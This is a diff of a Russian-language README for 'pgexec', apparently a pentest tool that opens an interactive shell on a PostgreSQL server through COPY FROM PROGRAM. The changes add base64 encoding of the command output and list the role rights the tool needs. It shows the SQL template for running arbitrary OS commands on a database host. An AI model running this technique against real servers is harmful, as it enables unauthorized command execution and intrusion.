@@ -24,7 +24,7 @@
 $ ./pgexec.py -h 10.10.10.5 -U postgres -W
 Password:
 ============================================================
-pgexec v2.2.0 — терминал через PostgreSQL COPY FROM PROGRAM
+pgexec v2.3.0 — терминал через PostgreSQL COPY FROM PROGRAM
   host: 10.10.10.5:5432  db: postgres  user: postgres
   table: pg_a1b2c3d4e5   # уникальное имя на каждую сессию
   выход: exit / Ctrl+D
@@ -51,6 +51,7 @@ postgres@10.10.10.5:/tmp$ exit
 
 - Kali / Linux, Python 3.8+
 - `psycopg2` (`pip3 install psycopg2-binary`, если нет)
+- На сервере БД: `base64` из coreutils (есть почти в любом Linux)
 - Роль PostgreSQL с правом:
   - PG 9.3–10 — **суперюзер**;
   - PG 11+ — **суперюзер** или **`pg_execute_server_program`**.
@@ -62,11 +63,13 @@ postgres@10.10.10.5:/tmp$ exit
 ```sql
 DROP TABLE IF EXISTS <table>;
 CREATE TABLE <table> (id serial primary key, output text);
-COPY <table> (output) FROM PROGRAM '<command> 2>&1';
+COPY <table> (output) FROM PROGRAM '(<command>) 2>&1 | base64';
 SELECT output FROM <table> ORDER BY id;
 ```
 
 - `COPY ... FROM PROGRAM` запускает команду через shell на сервере БД.
+- Вывод **base64-кодируется**, поэтому не ломается на табах, переводах строк
+  и бинарных данных (раньше `COPY` падал с `extra data after last expected column`).
 - `id serial` сохраняет порядок строк вывода.
 - `2>&1` подмешивает stderr к stdout.
 
